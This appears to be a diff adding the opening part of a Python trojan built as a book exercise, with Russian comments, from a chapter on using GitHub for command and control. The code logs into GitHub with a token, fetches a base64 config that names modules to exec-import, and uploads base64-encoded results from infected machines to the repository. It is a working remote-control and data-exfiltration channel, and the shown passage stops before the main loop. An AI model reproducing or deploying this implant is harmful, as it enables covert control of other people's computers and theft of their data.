@@ -1,0 +1,35 @@
+import json, base64, sys, time, random, threading, os
+from github3 import login
+
+trojan_id = "abc"
+trojan_config = f"config/{trojan_id}.json"
+data_path = f"data/{trojan_id}/"
+
+def connect_to_github():
+    # В книге используются username/password, на практике рекомендуется использовать token
+    gh = login(token=open("mytoken.txt").read().strip())
+    repo = gh.repository("ваш_username", "chapter7")
+    branch = repo.branch("master")
+    return gh, repo, branch
+
+def get_file_contents(filepath):
+    gh, repo, branch = connect_to_github()
+    tree = branch.commit.commit.tree.to_tree().recurse()  # Обратите внимание на to_tree()
+    for filename in tree.tree:
+        if filepath in filename.path:
+            blob = repo.blob(filename._json_data['sha'])
+            return blob.content
+    return None
+
+def get_trojan_config():
+    config_json = get_file_contents(trojan_config)
+    config = json.loads(base64.b64decode(config_json))
+    for task in config:
+        if task['module'] not in sys.modules:
+            exec(f"import {task['module']}")
+    return config
+
+def store_module_result(data):
+    gh, repo, branch = connect_to_github()
+    remote_path = f"{data_path}{random.randint(1000, 100000)}.data"
+    repo.create_file(remote_path, "Commit message", base64.b64encode(data.encode()))
